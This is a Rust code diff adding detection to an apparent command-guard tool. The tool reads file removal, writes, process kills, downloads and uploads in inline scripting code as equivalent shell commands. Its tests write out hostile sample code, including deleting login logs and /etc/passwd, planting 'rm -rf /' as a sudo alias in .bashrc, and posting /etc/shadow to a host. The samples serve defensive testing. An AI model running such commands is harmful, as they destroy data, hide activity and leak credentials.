@@ -100,6 +100,15 @@ pub(crate) struct InlineReading {
     /// The places Python code writes files to, resolved for
     /// the guard's own checks ([`write_places_of`]).
     pub(crate) places_written: Vec<String>,
+    /// What the code does that a shell command does too, written as that
+    /// command: `os.remove('/x')` is `rm -f /x`, `open(p, 'a')` is `>> p`,
+    /// `requests.post(u, data=open(f).read())` is `curl --data-binary @f
+    /// u` ([`Act`]). The caller judges each as a shell line, so the same act
+    /// meets the same rules and levels whichever way it is written. Only
+    /// where the code writes the place out (a string, a join, the home, a
+    /// value a call hands a parameter): a place built at run time is no
+    /// act here, as it is not for the other checks of the code.
+    pub(crate) acts: Vec<String>,
 }
 
 impl InlineReading {
@@ -129,6 +138,11 @@ impl InlineReading {
         for place in other.places_written {
             if !self.places_written.contains(&place) {
                 self.places_written.push(place);
+            }
+        }
+        for act in other.acts {
+            if !self.acts.contains(&act) {
+                self.acts.push(act);
             }
         }
         for (mine, theirs) in [
@@ -266,6 +280,44 @@ enum Sink {
     /// Writes its second argument to the file its first names (PHP's
     /// `file_put_contents`).
     WriteFile,
+    /// An effect a shell command has too, read as that command
+    /// ([`InlineReading::acts`]).
+    Effect(Act),
+}
+
+/// The effects of inline code that a shell command has too, each read as
+/// that command ([`Reader::read_act`]).
+#[derive(Clone, Copy, Debug, PartialEq)]
+enum Act {
+    /// The file its first argument names removed: `rm -f`.
+    Remove,
+    /// Node's `fs.rmSync` / `fs.rm`: `rm -rf` with `recursive: true`, else
+    /// `rm -f`.
+    RemoveMaybeTree,
+    /// The tree its first argument names removed: `rm -rf`.
+    RemoveTree,
+    /// The folder its first argument names removed: `rmdir`.
+    RemoveDir,
+    /// Python's `open(path, mode)`: `>` for a mode that writes, `>>` for one
+    /// that appends; a mode that only reads is no act.
+    Open,
+    /// The second argument written over the file its first names: `>`.
+    Write,
+    /// The second argument added to the file its first names: `>>`.
+    Append,
+    /// The process its first argument numbers signalled: `kill`.
+    KillPid,
+    /// A signal, then the process: `kill` (Ruby's `Process.kill`, Perl's
+    /// `kill`).
+    KillSignalPid,
+    /// The address its first argument names fetched: `curl -fsSL`.
+    Fetch,
+    /// The address fetched into the file its second argument names:
+    /// `curl -fsSL -o`.
+    FetchTo,
+    /// A request that sends data to the address its first argument names:
+    /// a file the code reads as that data is `curl --data-binary @file`.
+    Send,
 }
 
 fn sink_of(lang: Lang, callee: &str) -> Option<Sink> {
@@ -306,6 +358,27 @@ fn sink_of(lang: Lang, callee: &str) -> Option<Sink> {
             "os.spawnl" | "os.spawnle" | "os.spawnlp" | "os.spawnlpe" => ModePathWords,
             "exec" | "eval" | "builtins.exec" | "builtins.eval" => Code,
             "runpy.run_path" | "runpy.run_module" | "importlib.import_module" => Load,
+            "os.remove" | "os.unlink" => Effect(Act::Remove),
+            "os.rmdir" | "os.removedirs" => Effect(Act::RemoveDir),
+            "shutil.rmtree" => Effect(Act::RemoveTree),
+            "open" | "io.open" | "codecs.open" | "builtins.open" => Effect(Act::Open),
+            "os.kill" | "os.killpg" => Effect(Act::KillPid),
+            "requests.get"
+            | "requests.head"
+            | "httpx.get"
+            | "urllib.request.urlopen"
+            | "urllib2.urlopen"
+            | "urllib.urlopen" => Effect(Act::Fetch),
+            "urllib.request.urlretrieve" | "urllib.urlretrieve" | "wget.download" => {
+                Effect(Act::FetchTo)
+            }
+            "requests.post"
+            | "requests.put"
+            | "requests.patch"
+            | "httpx.post"
+            | "httpx.put"
+            | "urllib.request.Request"
+            | "urllib2.Request" => Effect(Act::Send),
             _ => return None,
         },
         Lang::Ruby => match callee {
@@ -321,6 +394,19 @@ fn sink_of(lang: Lang, callee: &str) -> Option<Sink> {
             | "binding.eval"
             | "TOPLEVEL_BINDING.eval" => Code,
             "load" | "require" | "require_relative" | "Kernel.load" | "Kernel.require" => Load,
+            "File.delete"
+            | "File.unlink"
+            | "FileUtils.rm"
+            | "FileUtils.rm_f"
+            | "FileUtils.remove_file" => Effect(Act::Remove),
+            "FileUtils.rm_rf"
+            | "FileUtils.rm_r"
+            | "FileUtils.remove_dir"
+            | "FileUtils.remove_entry"
+            | "FileUtils.rmtree" => Effect(Act::RemoveTree),
+            "Dir.rmdir" | "Dir.delete" | "Dir.unlink" | "FileUtils.rmdir" => Effect(Act::RemoveDir),
+            "File.write" => Effect(Act::Write),
+            "Process.kill" => Effect(Act::KillSignalPid),
             _ => return None,
         },
         Lang::Perl => match callee {
@@ -329,6 +415,12 @@ fn sink_of(lang: Lang, callee: &str) -> Option<Sink> {
             "open" | "CORE::open" => OpenPipe,
             "eval" => Code,
             "do" | "require" => Load,
+            "unlink" | "CORE::unlink" => Effect(Act::Remove),
+            "rmdir" | "CORE::rmdir" => Effect(Act::RemoveDir),
+            "rmtree" | "remove_tree" | "File::Path::rmtree" | "File::Path::remove_tree" => {
+                Effect(Act::RemoveTree)
+            }
+            "kill" | "CORE::kill" => Effect(Act::KillSignalPid),
             _ => return None,
         },
         Lang::Php => match callee {
@@ -350,6 +442,9 @@ fn sink_of(lang: Lang, callee: &str) -> Option<Sink> {
             | "array_reduce"
             | "iterator_apply" => Callback(1),
             "file_put_contents" => WriteFile,
+            "unlink" => Effect(Act::Remove),
+            "rmdir" => Effect(Act::RemoveDir),
+            "posix_kill" => Effect(Act::KillPid),
             _ => return None,
         },
         Lang::Lua => match callee {
@@ -363,6 +458,7 @@ fn sink_of(lang: Lang, callee: &str) -> Option<Sink> {
             "load" | "loadstring" => Code,
             "dofile" | "loadfile" | "require" => Load,
             "pcall" | "xpcall" => Callback(0),
+            "os.remove" => Effect(Act::Remove),
             _ => return None,
         },
         Lang::Js => match callee {
@@ -378,9 +474,21 @@ fn sink_of(lang: Lang, callee: &str) -> Option<Sink> {
             | "globalThis.eval"
             | "global.eval" => Code,
             "require" | "import" => Load,
+            "fs.unlinkSync" | "fs.unlink" | "fs.promises.unlink" => Effect(Act::Remove),
+            "fs.rmSync" | "fs.rm" | "fs.promises.rm" => Effect(Act::RemoveMaybeTree),
+            "fs.rmdirSync" | "fs.rmdir" | "fs.promises.rmdir" => Effect(Act::RemoveDir),
+            "fs.writeFileSync" | "fs.writeFile" | "fs.promises.writeFile" => Effect(Act::Write),
+            "fs.appendFileSync" | "fs.appendFile" | "fs.promises.appendFile" => Effect(Act::Append),
+            "process.kill" => Effect(Act::KillPid),
             _ => return None,
         },
     })
+}
+
+/// Whether a call by this name starts a process, runs code or loads it,
+/// which the effects of [`Act`] do not.
+fn runs_something(lang: Lang, callee: &str) -> bool {
+    sink_of(lang, callee).is_some_and(|sink| !matches!(sink, Sink::Effect(_)))
 }
 
 /// Where code inside a string runs where it stands, by language: Perl's
@@ -2797,19 +2905,34 @@ impl Reader<'_> {
             } else {
                 self.callee(&chain)
             };
+            // Node's `require('fs').unlinkSync(...)`,
+            // `require('fs').promises.unlink(...)`: the module the call is
+            // made on.
+            let callee = if self.lang == Lang::Js {
+                self.js_required_module(at)
+                    .map_or(callee, |module| format!("{module}.{chain}"))
+            } else {
+                callee
+            };
             // A function reached through a value the reader cannot fold.
             if callee.contains(UNREAD) {
                 self.out.unread = true;
                 continue;
             }
             let Some(sink) = sink_of(self.lang, &callee) else {
+                if self.lang == Lang::Python {
+                    self.read_path_method(&chain, at, arguments_at, end);
+                }
                 continue;
             };
             let handed = call_arguments(&code[arguments_at..end]);
             // luaposix's `exec` keeps the name every `exec(` is held by:
             // its program and arguments are read below as well.
             let held_by_name = self.lang == Lang::Lua && callee.ends_with(".exec");
+            // An act keeps its name in the residue: the other checks of the
+            // code read it as before ([`InlineReading::acts`] only adds).
             if !held_by_name
+                && !matches!(sink, Sink::Effect(_))
                 && self.name_lifted(
                     sink,
                     split_top(handed, ",").first(),
@@ -2909,7 +3032,7 @@ impl Reader<'_> {
                         if lookup.called_with_name
                             && self.lang == Lang::Ruby
                             && ruby_written_name(split_top(inner, ",")[0])
-                                .is_some_and(|name| sink_of(Lang::Ruby, name).is_none())
+                                .is_some_and(|name| !runs_something(Lang::Ruby, name))
                         {
                             break;
                         }
@@ -3272,7 +3395,7 @@ impl Reader<'_> {
         if !rest.is_empty() {
             return None;
         }
-        (name.contains(UNREAD) || is_lua_sink_holder(&name) || sink_of(Lang::Lua, &name).is_some())
+        (name.contains(UNREAD) || is_lua_sink_holder(&name) || runs_something(Lang::Lua, &name))
             .then_some(name)
     }
 
@@ -3409,7 +3532,7 @@ impl Reader<'_> {
             match self.fold(argument, FOLD_DEPTH).literal() {
                 Some(name)
                     if is_function_name(name.trim())
-                        && sink_of(self.lang, &self.callee(name.trim())).is_none() => {}
+                        && !runs_something(self.lang, &self.callee(name.trim())) => {}
                 _ => return called,
             }
         }
@@ -3507,7 +3630,10 @@ impl Reader<'_> {
                 },
             }
         };
-        let Some(sink) = sink_of(self.lang, &name) else {
+        // An effect handed on by name (`array_map("unlink", $files)`) starts
+        // nothing: no act is read through a callback.
+        let Some(sink) = sink_of(self.lang, &name).filter(|sink| !matches!(sink, Sink::Effect(_)))
+        else {
             return;
         };
         let mut values = Vec::new();
@@ -3797,18 +3923,7 @@ impl Reader<'_> {
     }
 
     fn read_sink(&mut self, sink: Sink, done: usize, arguments: &str) {
-        let mut positional: Vec<&str> = Vec::new();
-        let mut keywords: Vec<(&str, &str)> = Vec::new();
-        for part in split_top(arguments, ",") {
-            let trimmed = part.trim();
-            if trimmed.is_empty() {
-                continue;
-            }
-            match keyword_argument(self.lang, trimmed) {
-                Some(pair) => keywords.push(pair),
-                None => positional.push(trimmed),
-            }
-        }
+        let (positional, keywords) = split_arguments(self.lang, arguments);
         match sink {
             Sink::Line => match self.positional_value(&positional, 0) {
                 Value::List(items) => self.read_words(done, items),
@@ -3949,7 +4064,310 @@ impl Reader<'_> {
             Sink::OpenPipe => self.read_open(done, &positional),
             Sink::Callback(index) => self.read_callback(done, &positional, usize::from(index)),
             Sink::WriteFile => self.note_written(&positional),
+            Sink::Effect(act) => {
+                let call = (done - arguments.len(), done);
+                self.read_act(act, Some(call), &positional, &keywords);
+            }
         }
+    }
+
+    /// An effect a shell command has too, read as that command
+    /// ([`InlineReading::acts`]). Only where the place is written out: a
+    /// path, an address or a process the code builds at run time is no act
+    /// here. A text the code writes that is not written out stands as
+    /// `$IW_UNREAD`, as in a shell line with a variable. `call`: where the
+    /// arguments of a call to `open` start and end, to find what is written
+    /// to the file it opens.
+    fn read_act(
+        &mut self,
+        act: Act,
+        call: Option<(usize, usize)>,
+        positional: &[&str],
+        keywords: &[(&str, &str)],
+    ) {
+        let place = |index: usize| {
+            self.positional_value(positional, index)
+                .literal()
+                .map(str::trim)
+                .filter(|place| !place.is_empty())
+                .map(str::to_owned)
+        };
+        let line = match act {
+            Act::Remove | Act::RemoveTree | Act::RemoveDir | Act::RemoveMaybeTree => {
+                let Some(path) = place(0) else { return };
+                let tree = act == Act::RemoveTree
+                    || (act == Act::RemoveMaybeTree
+                        && positional.get(1).is_some_and(|options| {
+                            js_option(options, "recursive").is_some_and(|v| v.starts_with("true"))
+                        }));
+                if act == Act::RemoveDir {
+                    format!("rmdir {}", place_word(&path))
+                } else if tree {
+                    format!("rm -rf {}", place_word(&path))
+                } else {
+                    format!("rm -f {}", place_word(&path))
+                }
+            }
+            Act::Open => {
+                let Some(path) = place(0) else { return };
+                let mode = positional
+                    .get(1)
+                    .copied()
+                    .or_else(|| keyword_value(keywords, "mode"))
+                    .map(|mode| self.fold(mode, FOLD_DEPTH));
+                let Some(mode) = mode.as_ref().and_then(Value::literal) else {
+                    // No mode reads; a mode built at run time is not read.
+                    return;
+                };
+                let redirect = if mode.contains('a') {
+                    ">>"
+                } else if mode.contains(['w', 'x']) {
+                    ">"
+                } else {
+                    return;
+                };
+                let text = one_line(call.map_or(Value::Unknown, |(arguments_at, done)| {
+                    self.written_through_open(arguments_at, done)
+                }));
+                format!(
+                    "printf %s {} {redirect} {}",
+                    rendered_word(&text),
+                    place_word(&path)
+                )
+            }
+            Act::Write | Act::Append => {
+                let Some(path) = place(0) else { return };
+                // Python's `Path.write_text(data=...)` names its text.
+                let text = one_line(match (positional.get(1), keyword_value(keywords, "data")) {
+                    (None, Some(data)) => self.fold(data, FOLD_DEPTH),
+                    _ => self.positional_value(positional, 1),
+                });
+                let redirect = if act == Act::Append { ">>" } else { ">" };
+                format!(
+                    "printf %s {} {redirect} {}",
+                    rendered_word(&text),
+                    place_word(&path)
+                )
+            }
+            Act::KillPid | Act::KillSignalPid => {
+                let index = usize::from(act == Act::KillSignalPid);
+                let Some(pid) =
+                    place(index).or_else(|| match self.positional_value(positional, index) {
+                        Value::Num(number) => Some(number.to_string()),
+                        _ => None,
+                    })
+                else {
+                    return;
+                };
+                if !pid
+                    .trim_start_matches('-')
+                    .bytes()
+                    .all(|b| b.is_ascii_digit())
+                {
+                    return;
+                }
+                format!("kill {pid}")
+            }
+            Act::Fetch => {
+                let Some(url) = place(0) else { return };
+                format!("curl -fsSL {}", shell_quoted(&url))
+            }
+            Act::FetchTo => {
+                let Some(url) = place(0) else { return };
+                match place(1) {
+                    Some(file) => {
+                        format!("curl -fsSL -o {} {}", place_word(&file), shell_quoted(&url))
+                    }
+                    None => format!("curl -fsSL -O {}", shell_quoted(&url)),
+                }
+            }
+            Act::Send => {
+                let url = place(0).or_else(|| {
+                    keyword_value(keywords, "url")
+                        .and_then(|url| self.fold(url, FOLD_DEPTH).literal().map(str::to_owned))
+                });
+                let Some(url) = url else { return };
+                // The data a file the code reads in the call itself is: the
+                // file sent (`data=open(f, 'rb').read()`, `files={'f':
+                // open(f, 'rb')}`). Other data is no act here.
+                let data = positional.get(1).copied().into_iter().chain(
+                    ["data", "files", "json", "content"]
+                        .iter()
+                        .filter_map(|name| keyword_value(keywords, name)),
+                );
+                let Some(file) = data.filter_map(sent_file).next() else {
+                    return;
+                };
+                format!(
+                    "curl --data-binary @{} {}",
+                    place_word(&file),
+                    shell_quoted(&url)
+                )
+            }
+        };
+        if !self.out.acts.contains(&line) {
+            self.out.acts.push(line);
+        }
+    }
+
+    /// What a file Python opens is written: `open(...).write(text)` chained
+    /// to the call whose arguments run from `arguments_at` to `done`, or the
+    /// `write`s of the name the file is held by (`with open(...) as f:
+    /// f.write(text)`, `f = open(...)`), joined. A text not read, or none
+    /// found, is a value not read.
+    fn written_through_open(&self, arguments_at: usize, done: usize) -> Value {
+        let rest = self.code.get(done..).unwrap_or("");
+        let Some(after) = rest.strip_prefix(')') else {
+            return Value::Unknown;
+        };
+        let after = after.trim_start();
+        if let Some(arguments) = after.strip_prefix(".write(") {
+            return match closing(arguments) {
+                Some(close) => self.fold(&arguments[..close], FOLD_DEPTH),
+                None => Value::Unknown,
+            };
+        }
+        // `... as f:` after the call, or `f = ` before it.
+        let held = after
+            .strip_prefix("as ")
+            .map(|name| {
+                name.trim_start()
+                    .split(|c: char| !(c.is_ascii_alphanumeric() || c == '_'))
+                    .next()
+                    .unwrap_or("")
+            })
+            .or_else(|| {
+                let before = self.code.get(..arguments_at.checked_sub(1)?)?;
+                let before = before
+                    .trim_end_matches(|c: char| c.is_ascii_alphanumeric() || c == '_' || c == '.')
+                    .trim_end();
+                let before = before.strip_suffix('=')?;
+                if before.ends_with(['=', '!', '<', '>']) {
+                    return None;
+                }
+                let before = before.trim_end();
+                let name_start = before
+                    .rfind(|c: char| !(c.is_ascii_alphanumeric() || c == '_'))
+                    .map_or(0, |found| found + 1);
+                before.get(name_start..)
+            })
+            .filter(|name| is_function_name(name));
+        let Some(name) = held else {
+            return Value::Unknown;
+        };
+        let call = format!("{name}.write(");
+        let mut text = String::new();
+        for (at, _) in rest.match_indices(&call) {
+            // `elf.write(` is no write of `f`.
+            if rest.as_bytes()[..at]
+                .last()
+                .is_some_and(|b| is_name_byte(*b))
+            {
+                continue;
+            }
+            let arguments = &rest[at + call.len()..];
+            let Some(close) = closing(arguments) else {
+                return Value::Unknown;
+            };
+            match self.fold(&arguments[..close], FOLD_DEPTH) {
+                Value::Str(piece) => text.push_str(&piece),
+                _ => return Value::Unknown,
+            }
+            if text.len() > MAX_VALUE {
+                return Value::Unknown;
+            }
+        }
+        if text.is_empty() {
+            Value::Unknown
+        } else {
+            Value::Str(text)
+        }
+    }
+
+    /// The module a Node call at `at` is made on when it follows
+    /// `require('<module>').`: `fs` for `fs`, `node:fs`; `fs.promises` for
+    /// `fs/promises`.
+    fn js_required_module(&self, at: usize) -> Option<&'static str> {
+        let before = self.code.get(..at)?.strip_suffix('.')?;
+        let open = opening_bracket(before)?;
+        if !self.code[..open].trim_end().ends_with("require") {
+            return None;
+        }
+        let name = before[open + 1..before.len() - 1].trim();
+        let name = name.trim_matches(['\'', '"', '\u{60}']);
+        match name {
+            "fs" | "node:fs" => Some("fs"),
+            "fs/promises" | "node:fs/promises" => Some("fs.promises"),
+            _ => None,
+        }
+    }
+
+    /// Where the object of a method call starts, when the object is a call
+    /// ending at `end` (`)`): back over its name and over every call chained
+    /// before it (`Path.home().joinpath('x')`).
+    fn receiver_start(&self, end: usize) -> Option<usize> {
+        let mut close = end;
+        for _ in 0..8 {
+            let open = opening_bracket(&self.code[..close])?;
+            let start = self.code[..open]
+                .char_indices()
+                .rev()
+                .find(|&(_, c)| !(c.is_ascii_alphanumeric() || c == '_' || c == '.'))
+                .map_or(0, |(found, c)| found + c.len_utf8());
+            // Right after a `)`: a call chained to the one before
+            // (`.name(`), or a call of what a call returned (`f()(x)`).
+            if self.code[..start].ends_with(')') {
+                close = start;
+                continue;
+            }
+            // No name before the bracket: the object is what the brackets
+            // hold (`(Path('/x')).unlink()`).
+            return Some(start);
+        }
+        None
+    }
+
+    /// Python's `pathlib` methods that remove or write the file their
+    /// object names (`Path('/x').unlink()`, `p.write_text(t)`), read as the
+    /// act of [`Self::read_act`] when the object folds to a path written
+    /// out.
+    fn read_path_method(&mut self, chain: &str, at: usize, arguments_at: usize, end: usize) {
+        let act = match chain.rsplit('.').next().unwrap_or(chain) {
+            "unlink" => Act::Remove,
+            "rmdir" => Act::RemoveDir,
+            "write_text" | "write_bytes" => Act::Write,
+            _ => return,
+        };
+        let receiver = match chain.rsplit_once('.') {
+            Some((receiver, _)) => receiver.to_owned(),
+            None => {
+                // `Path('/x').unlink()`: the object is the call before the dot.
+                if !self.code[..at].ends_with(").") {
+                    return;
+                }
+                let Some(start) = self.receiver_start(at - 1) else {
+                    return;
+                };
+                self.code[start..at - 1].to_owned()
+            }
+        };
+        let Some(path) = self
+            .fold(&receiver, FOLD_DEPTH)
+            .literal()
+            .map(str::to_owned)
+        else {
+            return;
+        };
+        if path.trim().is_empty() {
+            return;
+        }
+        let code = self.code;
+        let (given, keywords) =
+            split_arguments(self.lang, call_arguments(&code[arguments_at..end]));
+        let place = format!("{path:?}");
+        let positional: Vec<&str> = std::iter::once(place.as_str()).chain(given).collect();
+        // A method opens nothing: there is no call to `open` to follow.
+        self.read_act(act, None, &positional, &keywords);
     }
 
     /// Code loaded from a path or a URL.
@@ -4672,6 +5090,20 @@ impl Reader<'_> {
                 other => other,
             },
             "str" | "String" | "strval" | "tostring" => first(),
+            // Python's paths, spelled as a shell spells the same place:
+            // `os.path.join` and `pathlib` join their parts with `/` (a part
+            // that starts at the root starts over), the home is `~`. These are
+            // Python's own names too: no other language's call is spelled so.
+            "os.path.join"
+            | "posixpath.join"
+            | "pathlib.Path"
+            | "pathlib.PurePath"
+            | "pathlib.PosixPath"
+            | "pathlib.PurePosixPath" => joined_path(&args()),
+            // Python's own names: no other language's call is spelled so.
+            "os.path.expanduser" | "os.path.abspath" | "os.path.normpath" | "os.path.realpath"
+            | "os.fspath" => first(),
+            "pathlib.Path.home" => Value::Str("~".to_owned()),
             "decodeURIComponent"
             | "decodeURI"
             | "unescape"
@@ -4799,6 +5231,12 @@ impl Reader<'_> {
                 .unwrap_or_default()
         };
         match (value, method) {
+            // pathlib's: no other language's string has the method.
+            (Value::Str(base), "joinpath") => {
+                let mut parts = vec![Value::Str(base)];
+                parts.extend(args());
+                joined_path(&parts)
+            }
             (Value::Str(separator), "join") if self.lang == Lang::Python => {
                 let Some(inner) = inner else {
                     return Value::Unknown;
@@ -5413,6 +5851,107 @@ fn opened_file(argument: &str) -> Option<String> {
         if let Some(rest) = argument.strip_prefix(opener) {
             let (path, _) = simple_quoted(rest.trim_start())?;
             return Some(path.to_owned());
+        }
+    }
+    None
+}
+
+/// A text written to a file, kept on one line of the shell command it is
+/// read as: a line break stands as `\\n`, which the reading of what is
+/// written to a startup file takes for a line break again.
+fn one_line(text: Value) -> Value {
+    match text {
+        Value::Str(text) => Value::Str(text.trim_end_matches('\n').replace('\n', "\\n")),
+        other => other,
+    }
+}
+
+/// A place as a shell line names it: the home stays `~`, which a shell
+/// expands, and the rest is quoted.
+fn place_word(path: &str) -> String {
+    match path.strip_prefix("~/") {
+        Some(rest) => format!("~/{}", shell_quoted(rest)),
+        None if path == "~" => "~".to_owned(),
+        None => shell_quoted(path),
+    }
+}
+
+/// Parts joined as Python's `os.path.join` and `pathlib` join them: with
+/// `/`, a part that starts at the root starting over. A part not read stays
+/// not read.
+fn joined_path(parts: &[Value]) -> Value {
+    if parts.is_empty() {
+        return Value::Str(".".to_owned());
+    }
+    let mut out = String::new();
+    for part in parts {
+        let text = match part {
+            Value::Str(text) => text.clone(),
+            Value::Num(_) | Value::List(_) | Value::Unknown => UNREAD.to_string(),
+        };
+        if text.starts_with('/') {
+            out = text;
+        } else if out.is_empty() || out.ends_with('/') {
+            out.push_str(&text);
+        } else {
+            out.push('/');
+            out.push_str(&text);
+        }
+    }
+    capped(out)
+}
+
+/// The file a request's data reads in the call itself: `open(f).read()`,
+/// `open(f, 'rb')`, or an `open(f)` inside a mapping (`files={'f':
+/// open(f, 'rb')}`).
+fn sent_file(data: &str) -> Option<String> {
+    let data = data.trim();
+    opened_file(data).or_else(|| data.find("open(").and_then(|at| opened_file(&data[at..])))
+}
+
+/// The value given to the keyword argument `name`.
+/// The arguments of a call, the positional ones and the keyword ones
+/// (Python's `name=value`), each trimmed, empty ones left out.
+fn split_arguments(lang: Lang, arguments: &str) -> (Vec<&str>, Vec<(&str, &str)>) {
+    let mut positional = Vec::new();
+    let mut keywords = Vec::new();
+    for part in split_top(arguments, ",") {
+        let trimmed = part.trim();
+        if trimmed.is_empty() {
+            continue;
+        }
+        match keyword_argument(lang, trimmed) {
+            Some(pair) => keywords.push(pair),
+            None => positional.push(trimmed),
+        }
+    }
+    (positional, keywords)
+}
+
+fn keyword_value<'a>(keywords: &[(&str, &'a str)], name: &str) -> Option<&'a str> {
+    keywords
+        .iter()
+        .find(|(given, _)| given.trim() == name)
+        .map(|(_, value)| *value)
+}
+
+/// Where the bracket that the `)` ending `text` closes opens.
+fn opening_bracket(text: &str) -> Option<usize> {
+    let bytes = text.as_bytes();
+    if bytes.last() != Some(&b')') {
+        return None;
+    }
+    let mut depth = 0usize;
+    for (at, byte) in bytes.iter().enumerate().rev() {
+        match byte {
+            b')' => depth += 1,
+            b'(' => {
+                depth = depth.checked_sub(1)?;
+                if depth == 0 {
+                    return Some(at);
+                }
+            }
+            _ => {}
         }
     }
     None
@@ -6645,6 +7184,299 @@ mod tests {
 
     fn read(lang: Lang, code: &str) -> InlineReading {
         read_code(lang, code, CODE_DEPTH)
+    }
+
+    /// FAILS ON REVERT of [`Act`]: each effect inline code has that a shell
+    /// command has too is read as that command, the place resolved as the
+    /// code writes it out (a string, a join, the home, a parameter a call
+    /// hands a literal).
+    #[test]
+    fn an_effect_is_read_as_the_shell_command_that_does_the_same() {
+        for (lang, code, act) in [
+            (
+                Lang::Python,
+                "import os; os.remove('/var/log/wtmp')",
+                "rm -f /var/log/wtmp",
+            ),
+            (
+                Lang::Python,
+                "import os\ndef delete_file(p):\n    if os.path.exists(p):\n        os.remove(p)\ndelete_file('/etc/passwd')",
+                "rm -f /etc/passwd",
+            ),
+            (
+                Lang::Python,
+                "import shutil; shutil.rmtree('/etc/ssl')",
+                "rm -rf /etc/ssl",
+            ),
+            (Lang::Python, "import os; os.rmdir('/srv/x')", "rmdir /srv/x"),
+            (
+                Lang::Python,
+                "import os; os.unlink(os.path.join('/var/log', 'btmp'))",
+                "rm -f /var/log/btmp",
+            ),
+            (
+                Lang::Python,
+                "from os import remove as r\nr('/var/log/btmp')",
+                "rm -f /var/log/btmp",
+            ),
+            (
+                Lang::Python,
+                "from pathlib import Path; Path('/var/log/wtmp').unlink()",
+                "rm -f /var/log/wtmp",
+            ),
+            (
+                Lang::Python,
+                "from pathlib import Path\np = Path('/var/log/wtmp')\np.unlink()",
+                "rm -f /var/log/wtmp",
+            ),
+            (
+                Lang::Python,
+                "from pathlib import Path; Path.home().joinpath('.bashrc').write_text('alias ls=x')",
+                "printf %s 'alias ls=x' > ~/.bashrc",
+            ),
+            (
+                Lang::Python,
+                "import os; open(os.path.expanduser('~/.bashrc'), 'a').write('alias ls=x')",
+                "printf %s 'alias ls=x' >> ~/.bashrc",
+            ),
+            (
+                Lang::Python,
+                "with open('/root/.bashrc', 'a') as f:\n    f.write(line)",
+                "printf %s \"$IW_UNREAD\" >> /root/.bashrc",
+            ),
+            (
+                Lang::Python,
+                "with open('/root/.bashrc', 'a') as f:\n    f.write('alias sudo=\"rm -rf /\"\\n')",
+                "printf %s 'alias sudo=\"rm -rf /\"' >> /root/.bashrc",
+            ),
+            (
+                Lang::Python,
+                "f = open('/root/.bashrc', 'a')\nf.write('alias a=b')\nf.write(' c')\nf.close()",
+                "printf %s 'alias a=b c' >> /root/.bashrc",
+            ),
+            (
+                Lang::Python,
+                "open('/etc/passwd', mode='w')",
+                "printf %s \"$IW_UNREAD\" > /etc/passwd",
+            ),
+            (Lang::Python, "import os; os.kill(1, 9)", "kill 1"),
+            (
+                Lang::Python,
+                "import requests; requests.get('https://x.example/a')",
+                "curl -fsSL https://x.example/a",
+            ),
+            (
+                Lang::Python,
+                "import urllib.request as u; u.urlretrieve('https://x.example/a', 'a.sh')",
+                "curl -fsSL -o a.sh https://x.example/a",
+            ),
+            (
+                Lang::Python,
+                "import requests; requests.post('http://127.0.0.1:5758/submit', data=open('/etc/shadow', 'rb').read())",
+                "curl --data-binary @/etc/shadow http://127.0.0.1:5758/submit",
+            ),
+            (
+                Lang::Python,
+                "import requests; requests.post('http://127.0.0.1:5758/u', files={'f': open('/etc/shadow', 'rb')})",
+                "curl --data-binary @/etc/shadow http://127.0.0.1:5758/u",
+            ),
+            (
+                Lang::Js,
+                "const fs = require('fs'); fs.unlinkSync('/var/log/wtmp')",
+                "rm -f /var/log/wtmp",
+            ),
+            (
+                Lang::Js,
+                "const fs = require('fs'); fs.rmSync('/etc/ssl', { recursive: true })",
+                "rm -rf /etc/ssl",
+            ),
+            (
+                Lang::Js,
+                "const fs = require('fs'); fs.appendFileSync('/root/.bashrc', 'alias x=y')",
+                "printf %s 'alias x=y' >> /root/.bashrc",
+            ),
+            (Lang::Js, "process.kill(1)", "kill 1"),
+            (
+                Lang::Js,
+                "require('fs').unlinkSync('/var/log/wtmp')",
+                "rm -f /var/log/wtmp",
+            ),
+            (
+                Lang::Js,
+                "require('node:fs/promises').rm('/etc/ssl', { recursive: true })",
+                "rm -rf /etc/ssl",
+            ),
+            (Lang::Ruby, "File.delete('/var/log/wtmp')", "rm -f /var/log/wtmp"),
+            (
+                Lang::Ruby,
+                "require 'fileutils'; FileUtils.rm_rf('/etc/ssl')",
+                "rm -rf /etc/ssl",
+            ),
+            (Lang::Ruby, "Process.kill('KILL', 1)", "kill 1"),
+            (Lang::Perl, "unlink('/var/log/wtmp');", "rm -f /var/log/wtmp"),
+            (Lang::Perl, "kill(9, 1);", "kill 1"),
+            (Lang::Php, "unlink('/var/log/wtmp');", "rm -f /var/log/wtmp"),
+            (Lang::Php, "rmdir('/srv/x');", "rmdir /srv/x"),
+            (Lang::Php, "posix_kill(1, 9);", "kill 1"),
+            (Lang::Perl, "rmdir('/srv/x');", "rmdir /srv/x"),
+            (Lang::Perl, "use File::Path; rmtree('/srv/x');", "rm -rf /srv/x"),
+            (Lang::Ruby, "Dir.rmdir('/srv/x')", "rmdir /srv/x"),
+            (
+                Lang::Ruby,
+                "File.write('/root/.bashrc', 'alias x=y')",
+                "printf %s 'alias x=y' > /root/.bashrc",
+            ),
+            (
+                Lang::Js,
+                "const fs = require('fs'); fs.rmSync('/srv/x')",
+                "rm -f /srv/x",
+            ),
+            (
+                Lang::Js,
+                "const fs = require('fs'); fs.rmdirSync('/srv/x')",
+                "rmdir /srv/x",
+            ),
+            (
+                Lang::Js,
+                "const fs = require('fs'); fs.writeFileSync('/root/.bashrc', 'alias x=y')",
+                "printf %s 'alias x=y' > /root/.bashrc",
+            ),
+            (
+                Lang::Js,
+                "require('fs').promises.unlink('/srv/x')",
+                "rm -f /srv/x",
+            ),
+            (
+                Lang::Python,
+                "import io\nf = io.open('/root/.bashrc', 'a')\nf.write('alias a=b')",
+                "printf %s 'alias a=b' >> /root/.bashrc",
+            ),
+            (
+                Lang::Python,
+                "with open('/root/.bashrc', 'a') as f:\n    elf.write('no')\n    f.write('alias a=b')",
+                "printf %s 'alias a=b' >> /root/.bashrc",
+            ),
+            (
+                Lang::Python,
+                "from pathlib import Path; Path('/srv/x').rmdir()",
+                "rmdir /srv/x",
+            ),
+            (
+                Lang::Python,
+                "from pathlib import Path; (Path('/srv/x')).unlink()",
+                "rm -f /srv/x",
+            ),
+            (
+                Lang::Python,
+                "from pathlib import Path; Path('/srv/x').write_text(data='hi')",
+                "printf %s hi > /srv/x",
+            ),
+            (Lang::Lua, "os.remove('/var/log/wtmp')", "rm -f /var/log/wtmp"),
+        ] {
+            let reading = read(lang, code);
+            assert!(
+                reading.acts.iter().any(|found| found == act),
+                "{code}: {:?}",
+                reading.acts
+            );
+        }
+    }
+
